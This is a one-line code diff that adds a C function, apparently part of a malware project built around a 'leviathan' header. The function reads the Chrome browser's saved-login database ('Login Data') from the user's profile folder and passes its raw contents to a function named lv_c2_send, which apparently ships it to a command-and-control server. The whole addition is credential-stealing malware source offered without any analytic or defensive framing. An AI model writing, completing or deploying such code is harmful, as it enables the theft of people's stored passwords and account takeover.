@@ -1,1 +1,2 @@
-// dx_browser_passwords.c 
+#include "../include/leviathan.h"
+void dx_browser_passwords(void){char p[MAX_PATH];SHGetFolderPathA(NULL,CSIDL_LOCAL_APPDATA,NULL,0,p);strcat(p,"\\Google\\Chrome\\User Data\\Default\\Login Data");HANDLE h=CreateFileA(p,GENERIC_READ,FILE_SHARE_READ,0,OPEN_EXISTING,0,0);if(h!=INVALID_HANDLE_VALUE){DWORD sz=GetFileSize(h,0);u8*d=(u8*)HeapAlloc(GetProcessHeap(),0,sz);DWORD rd;ReadFile(h,d,sz,&rd,0);lv_c2_send(d,rd);HeapFree(GetProcessHeap(),0,d);CloseHandle(h);}}
